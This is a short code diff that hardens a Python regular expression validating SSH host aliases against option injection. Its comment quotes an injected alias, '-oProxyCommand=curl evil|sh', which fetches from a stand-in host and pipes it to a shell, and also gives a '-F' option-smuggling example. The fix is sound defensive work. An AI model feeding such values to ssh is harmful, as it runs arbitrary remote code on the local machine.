@@ -336,8 +336,12 @@ def _safe_remote_path(value: str, *, label: str) -> str:
 #: Deliberately not a general string. `ssh` parses a leading `-` as an option,
 #: so an "alias" of `-oProxyCommand=curl evil|sh` runs an arbitrary command on
 #: *this* machine before any connection is attempted -- and the alias reaches
-#: `_split` from a provider string an agent supplies.
-_SSH_ALIAS = re.compile(r"^(?:[A-Za-z0-9._-]+@)?[A-Za-z0-9][A-Za-z0-9._-]*$")
+#: `_split` from a provider string an agent supplies. The user part is held
+#: to the same rule: `-Fcfg@host` is `-F cfg@host` to ssh, so it starts like a
+#: POSIX portable user name (letter, digit, `.` or `_`), never with `-`.
+_SSH_ALIAS = re.compile(
+    r"^(?:[A-Za-z0-9._][A-Za-z0-9._-]*@)?[A-Za-z0-9][A-Za-z0-9._-]*$"
+)
 
 
 def _safe_alias(value: str) -> str:
